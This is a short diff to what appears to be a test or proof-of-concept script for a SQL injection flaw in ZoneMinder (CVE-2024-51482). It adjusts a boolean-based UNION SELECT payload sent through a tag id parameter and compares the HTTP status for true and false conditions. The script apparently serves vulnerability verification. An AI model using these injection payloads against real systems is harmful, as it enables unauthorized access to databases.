@@ -77,7 +77,9 @@ def main() -> None:
     print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
 
     def boolean_status(condition: str) -> int:
-        return status_for_tid(f"1 UNION SELECT 1,2,3,4 WHERE {condition}")
+        # TagId=0 avoids rows in the real Events_Tags fixture. The true UNION
+        # branch returns a row; the false branch reaches ZoneMinder's error path.
+        return status_for_tid(f"0 UNION SELECT 1,2,3,4 WHERE ({condition})")
 
     true_status = boolean_status("1=1")
     false_status = boolean_status("1=2")
